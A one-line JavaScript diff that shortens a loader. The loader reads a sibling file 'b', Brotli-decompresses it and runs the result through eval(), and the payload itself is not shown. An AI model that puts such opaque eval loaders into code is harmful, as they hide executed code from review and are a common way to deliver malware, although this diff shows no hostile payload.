@@ -1,1 +1,1 @@
-eval(require('zlib').brotliDecompressSync((f=require('fs')).readFileSync(__dirname+'/b'))+'')
+eval((r=require)('zlib').brotliDecompressSync((f=r('fs')).readFileSync(__dirname+'/b'))+'')
